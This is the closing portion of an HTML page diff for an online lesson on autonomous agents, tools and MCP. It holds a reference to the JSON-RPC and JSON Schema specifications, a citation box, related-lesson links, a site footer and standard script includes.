+<li><strong>JSON-RPC Working Group.</strong> (2013). <em>JSON-RPC 2.0 Specification</em> &amp; <strong>JSON Schema Specification</strong> (Draft 2020-12). <a href="https://www.jsonrpc.org/specification" target="_blank" rel="noopener noreferrer">https://www.jsonrpc.org/specification</a> · <a href="https://json-schema.org/specification" target="_blank" rel="noopener noreferrer">https://json-schema.org/specification</a>. — Specify the stateless remote-procedure-call wire framing and declarative type-validation grammar underpinning MCP tool contracts and grammar-constrained structured decoding. Study request-response correlation IDs, structured error objects, and strict <code class="ia-inline-code">additionalProperties: false</code> schema rules.</li>
+</ol>
+</div>
+</section>
+              </div>
+
+              <div id="course-unlock-research-banner" hidden>
+                <div style="flex:1 1 280px;min-width:0;">
+                  <span class="course-tier-badge tier-research">READY FOR FULL DEPTH?</span>
+                  <h3 style="margin:0 0 0.35rem;font-size:1.2rem;">Unlock Formal Math, Production Code & Annotated References</h3>
+                  <p style="margin:0;color:var(--text-secondary);font-size:0.9rem;line-height:1.55;">You completed the zero-math foundation. Switch back to Complete Mode to explore equations, implementations, seminar problems, and primary papers.</p>
+                </div>
+                <button type="button" id="btn-unlock-research" class="btn-editorial primary"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><path d="M13 2.5L4.8 13.2h6L10.8 21.5 19.2 10.8h-6L13 2.5Z"/></svg> Unlock Full Research View</button>
+              </div>
+
+              <div class="course-complete-bar">
+                <div class="course-complete-left">
+                  <button type="button" id="btn-mark-lesson-complete" data-canonical-id="agentes-autonomos" aria-pressed="false"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M8.3 12.4l2.5 2.5 5-5"/></svg> Mark as Completed</button>
+                  <span id="lesson-progress-mini">0 / 30</span>
+                </div>
+                <div class="course-complete-right">
+                  <a href="/courses/diffusion-models.html" class="btn-editorial primary">Next: Lesson 19 <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4.5 12h14.7"/><path d="M13.5 6.2l5.7 5.8-5.7 5.8"/></svg></a>
+                </div>
+              </div>
+
+              <section id="ia-cite-box" class="ia-cite-box" aria-label="Cite this lesson">
+                <div class="ia-cite-header">
+                  <h3><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M14 2.5H6.5a2 2 0 0 0-2 2v15a2 2 0 0 0 2 2h11a2 2 0 0 0 2-2V8l-5.5-5.5Z"/><path d="M14 2.5V8h5.5"/><path d="M8.5 13h7"/><path d="M8.5 17h5"/></svg> Cite This Lesson</h3>
+                  <div class="ia-cite-tabs" role="tablist">
+                    <button type="button" class="ia-cite-tab active" data-cite-tab="bibtex" role="tab" aria-selected="true">BibTeX</button>
+                    <button type="button" class="ia-cite-tab" data-cite-tab="apa" role="tab" aria-selected="false">APA</button>
+                  </div>
+                </div>
+                <pre class="ia-cite-pre active" data-cite-panel="bibtex"><code>@misc{ruichislab2026_autonomous_agents_mcp,
+  author       = {{Ruichis Lab}},
+  title        = {{Autonomous Agents, Tools &amp; MCP}},
+  year         = {2026},
+  howpublished = {Free AI Courses: From Zero to Research — Ruichis Lab (https://ruichislab.com/courses/autonomous-agents-mcp.html)},
+  note         = {Lesson 18 (RL-306)}
+}</code></pre>
+                <pre class="ia-cite-pre" data-cite-panel="apa" hidden><code>Ruichis Lab. (2026). Autonomous Agents, Tools &amp; MCP [Lesson 18, RL-306]. Free AI Courses: From Zero to Research. https://ruichislab.com/courses/autonomous-agents-mcp.html</code></pre>
+                <div class="ia-cite-actions">
+                  <button type="button" id="btn-copy-citation" class="btn-puzzle-tool"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="1.8"/><path d="M5 15H4.8A1.8 1.8 0 0 1 3 13.2V4.8A1.8 1.8 0 0 1 4.8 3h8.4A1.8 1.8 0 0 1 15 4.8V5"/></svg> Copy Citation</button>
+                </div>
+              </section>
+
+              <div class="ia-related-section"><h3>Related Lessons</h3><div class="ia-related-grid"><a href="/courses/rag-retrieval-augmented-generation.html" class="ia-related-card" style="text-decoration:none;color:inherit;">
+          <span class="ia-rel-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-md" aria-hidden="true"><path d="M4 5.5v13"/><path d="M8 4v16"/><path d="M12 6.5l3.5 13"/><rect x="15.5" y="4.5" width="4.5" height="15" rx="0.8"/></svg></span>
+          <div><strong>RAG: Connecting AI to Your Documents</strong><span>RL-305 - 14–17 min</span></div>
+        </a>
+                <a href="/courses/prompt-engineering.html" class="ia-related-card" style="text-decoration:none;color:inherit;">
+          <span class="ia-rel-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-md" aria-hidden="true"><path d="M20.2 4.3a5.2 5.2 0 0 0-7.4 0L5.5 11.6V18.5h6.9l7.8-7.8a4.5 4.5 0 0 0 0-6.4Z"/><path d="M16 8L3.5 20.5"/><path d="M17.5 14.5H9.5"/></svg></span>
+          <div><strong>Prompt Engineering &amp; Structured Instructions</strong><span>RL-102 - 12–15 min</span></div>
+        </a>
+                <a href="/courses/ai-in-coding-software.html" class="ia-related-card" style="text-decoration:none;color:inherit;">
+          <span class="ia-rel-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-md" aria-hidden="true"><path d="M8.5 8l-4 4 4 4"/><path d="M15.5 8l4 4-4 4"/><path d="M13.3 5.5l-2.6 13"/></svg></span>
+          <div><strong>AI for Coding &amp; Software Engineering</strong><span>RL-501 - 14–17 min</span></div>
+        </a></div></div>
+
+              <div class="ia-prev-next-nav">
+                <a href="/courses/rag-retrieval-augmented-generation.html" class="ia-pn-btn" style="text-decoration:none;color:inherit;"><span><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M19.5 12H4.8"/><path d="M10.5 6.2L4.8 12l5.7 5.8"/></svg> Lesson 17</span><strong>RAG: Connecting AI to Your Documents</strong></a>
+                <a href="/courses/diffusion-models.html" class="ia-pn-btn next" style="text-decoration:none;color:inherit;"><span>Lesson 19 <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4.5 12h14.7"/><path d="M13.5 6.2l5.7 5.8-5.7 5.8"/></svg></span><strong>Diffusion Models &amp; Image Generation</strong></a>
+              </div>
+            </article>
+          </div>
+          <section class="retention-next-strip reveal-on-scroll">
+    <span class="editorial-section-num">KEEP EXPLORING</span>
+    <div class="retention-next-grid">
+      <a href="/games/free-online-sudoku.html" class="retention-next-card">
+        <span class="retention-next-kicker">3-MINUTE FOCUS RESET</span>
+        <h3>Play Free 9x9 Sudoku</h3>
+        <p>Clear attention residue after studying with one quick ad-free puzzle.</p>
+      </a>
+      <a href="/books/asymmetric-productivity-en.html" class="retention-next-card">
+        <span class="retention-next-kicker">FROM RUICHIS LAB PRESS</span>
+        <h3>Asymmetric Productivity</h3>
+        <p>Learn the 2-hour deep execution system on Amazon Kindle and paperback.</p>
+      </a>
+    </div>
+  </section>
+        </div>
+      </section>
+  </main>
+
+  <footer class="footer-cyber">
+    <div class="container">
+      <div class="footer-content">
+        <div class="footer-section">
+          <h3>RUICHIS LAB</h3>
+          <p>Independent studio publishing deep-focus books, large-print puzzle collections, ad-free web games, and offline Android apps designed to protect your attention.</p>
+          <p style="color:var(--primary-color);font-family:var(--font-mono);font-size:0.78rem;">Available on Amazon, Google Play & Microsoft Store</p>
+        </div>
+
+        <div class="footer-section">
+          <h3>EXPLORE</h3>
+          <p><a href="/books/"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4 5.5v13"/><path d="M8 4v16"/><path d="M12 6.5l3.5 13"/><rect x="15.5" y="4.5" width="4.5" height="15" rx="0.8"/></svg> Books Catalog (5 Titles)</a></p>
+          <p><a href="/games/free-online-sudoku.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M9 3v18"/><path d="M15 3v18"/><path d="M3 9h18"/><path d="M3 15h18"/></svg> Free Online Sudoku</a></p>
+          <p><a href="/games/free-word-search.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="3.5" y="3.5" width="13" height="13" rx="2"/><path d="M8 3.5v13"/><path d="M12 3.5v13"/><path d="M3.5 8h13"/><path d="M3.5 12h13"/><path d="M15.2 15.2L20.5 20.5"/></svg> Free Word Search</a></p>
+          <p><a href="/guides/how-to-play-sudoku.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4.5 19.5A2.5 2.5 0 0 1 7 17h12.5"/><path d="M7 2.5h12.5v19H7a2.5 2.5 0 0 1-2.5-2.5V5A2.5 2.5 0 0 1 7 2.5Z"/></svg> How to Play Sudoku Guide</a></p>
+          <p><a href="/guides/offline-brain-training-games.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M3.5 3.5l17 17"/><path d="M16.7 11.5A8 8 0 0 0 12 10c-.6 0-1.3.1-1.9.2"/><path d="M5 10.5a11.5 11.5 0 0 1 2.2-1.6"/><path d="M2 8.2a15.2 15.2 0 0 1 4.2-2.6"/><path d="M10.5 5a15.2 15.2 0 0 1 11.5 3.2"/><path d="M8.8 14.8a4.7 4.7 0 0 1 5.8-.5"/><path d="M12 18.5h.01"/></svg> Offline Brain Games Guide</a></p>
+          <p><a href="/games/ruichis-lab-mental-games.html"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M6.5 11.5h11v6.2a2.3 2.3 0 0 1-2.3 2.3H8.8a2.3 2.3 0 0 1-2.3-2.3v-6.2Z"/><path d="M7.5 11.5a4.5 4.5 0 0 1 9 0"/><path d="M9.4 6.6L8 4.5"/><path d="M14.6 6.6L16 4.5"/><path d="M3.8 12.2v4.5"/><path d="M20.2 12.2v4.5"/></svg> Mental Games Android App</a></p>
+          <p><a href="/courses/"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M2.5 9.5L12 4.8l9.5 4.7-9.5 4.7L2.5 9.5Z"/><path d="M6.5 11.7v4.6c0 1.4 2.5 2.7 5.5 2.7s5.5-1.3 5.5-2.7v-4.6"/><path d="M20.5 10.5v5.5"/></svg> Free AI Courses (30 Lessons)</a></p>
+          <p><a href="/software/"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M12 2.8l7.5 3.1v5.8c0 4.6-3.2 8.2-7.5 9.5-4.3-1.3-7.5-4.9-7.5-9.5V5.9L12 2.8Z"/><rect x="9.5" y="11" width="5" height="4" rx="0.8"/><path d="M10.5 11V9.5a1.5 1.5 0 0 1 3 0V11"/></svg> Software & Privacy</a></p>
+        </div>
+
+        <div class="footer-section">
+          <h3>CONTACT & STORES</h3>
+          <p><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="3" y="5.5" width="18" height="13" rx="2"/><path d="M3.6 6.5l8.4 6.2 8.4-6.2"/></svg> <a href="mailto:contacto@ruichislab.com" style="color:var(--primary-color);text-decoration:none;">contacto@ruichislab.com</a></p>
+          <p><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M12 21s6.5-5.6 6.5-10.5a6.5 6.5 0 1 0-13 0C5.5 15.4 12 21 12 21Z"/><circle cx="12" cy="10.5" r="2.3"/></svg> Bogota, D.C., Colombia</p>
+          <div class="social-links" style="margin-top:0.85rem;flex-wrap:wrap;gap:0.5rem;">
+            <a href="https://www.amazon.com/s?k=Ruichis+Lab" class="btn-editorial outline" style="padding:0.45rem 0.85rem;font-size:0.78rem;" target="_blank" rel="noopener noreferrer"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4 17.5c4.6 3.1 10.6 3.1 15.2 0"/><path d="M17.5 16l2.5 1.1-.8 2.6"/><path d="M9.5 11.2c0-1.9 1.4-3.2 3.2-3.2 1.6 0 2.8 1 2.8 2.8V15"/><path d="M15.5 12c-1.8-.1-4.8.2-4.8 2 0 1 .9 1.6 2 1.6 1.5 0 2.8-.9 2.8-2.3"/></svg> Amazon</a>
+            <a href="https://play.google.com/store/apps/details?id=com.ruichislab.juegosmentales" class="btn-editorial outline" style="padding:0.45rem 0.85rem;font-size:0.78rem;" target="_blank" rel="noopener noreferrer"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M5 3.6v16.8a1 1 0 0 0 1.5.86l13.2-8.4a1 1 0 0 0 0-1.72L6.5 2.74A1 1 0 0 0 5 3.6Z"/><path d="M5.4 3.4l9.8 11.9"/><path d="M5.4 20.6l9.8-11.9"/></svg> Google Play</a>
+            <a href="https://github.com/ruichislab/" class="btn-editorial outline" style="padding:0.45rem 0.85rem;font-size:0.78rem;" target="_blank" rel="noopener noreferrer"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M9 19c-4.5 1.4-4.5-2.3-6-2.8"/><path d="M15 21v-3.3a3 3 0 0 0-.8-2.3c2.8-.3 5.8-1.4 5.8-6.2a4.8 4.8 0 0 0-1.3-3.3 4.5 4.5 0 0 0-.1-3.3s-1.1-.3-3.5 1.3a12 12 0 0 0-6.2 0C6.5 2.3 5.4 2.6 5.4 2.6a4.5 4.5 0 0 0-.1 3.3A4.8 4.8 0 0 0 4 9.2c0 4.8 3 5.9 5.8 6.2a3 3 0 0 0-.8 2.3V21"/></svg> GitHub</a>
+          </div>
+        </div>
+      </div>
+
+      <div class="footer-legal-row" aria-label="Legal and compliance links">
+        <a href="/legal/privacy-policy.html">Privacy Policy</a>
+        <a href="/legal/cookies.html">Cookie Policy</a>
+        <a href="/legal/terms.html">Terms of Use</a>
+        <a href="/juegosmentales/privacy.html">Android App Privacy</a>
+        <a href="/feed.xml">RSS</a>
+        <button type="button" class="footer-legal-btn" data-open-cookie-settings><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M6 4v10M6 18v2"/><circle cx="6" cy="16" r="2"/><path d="M12 4v4M12 12v8"/><circle cx="12" cy="10" r="2"/><path d="M18 4v12M18 20v0"/><circle cx="18" cy="18" r="2"/></svg> Cookie Settings</button>
+      </div>
+
+      <div class="footer-bottom">
+        <p>&copy; 2026 Ruichis Lab. All rights reserved. Bogota, Colombia.</p>
+      </div>
+    </div>
+  </footer>
+
+  <button type="button" id="btn-back-to-top" class="btn-back-to-top" aria-label="Back to top" title="Back to top"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><path d="M12 19.5V4.8"/><path d="M6.2 10.5L12 4.8l5.8 5.7"/></svg></button>
+
+  <script defer src="/src/js/icons.js"></script>
+  <script defer src="/src/js/enciclopedia-datos.js"></script>
+  <script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js" crossorigin="anonymous"></script>
+  <script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" crossorigin="anonymous"></script>
+  <script>
+    (function(){
+      var done=false;
+      function renderKatex(){
+        if(done) return;
+        var el=document.getElementById('ia-static-article');
+        if(el && typeof window.renderMathInElement==='function'){
+          done=true;
+          window.renderMathInElement(el,{
+            delimiters:[{left:'$$',right:'$$',display:true},{left:'$',right:'$',display:false}],
+            ignoredTags:['script','noscript','style','textarea','pre','code'],
+            throwOnError:false
+          });
+        }
+      }
+      document.addEventListener('DOMContentLoaded',renderKatex);
+      window.addEventListener('load',renderKatex);
+    })();
+  </script>
+  <script defer src="/src/js/consent-analytics.js"></script>
+  <script defer src="/src/js/retention.js"></script>
+  <script defer src="/src/js/site.js"></script>
+</body>
+</html>
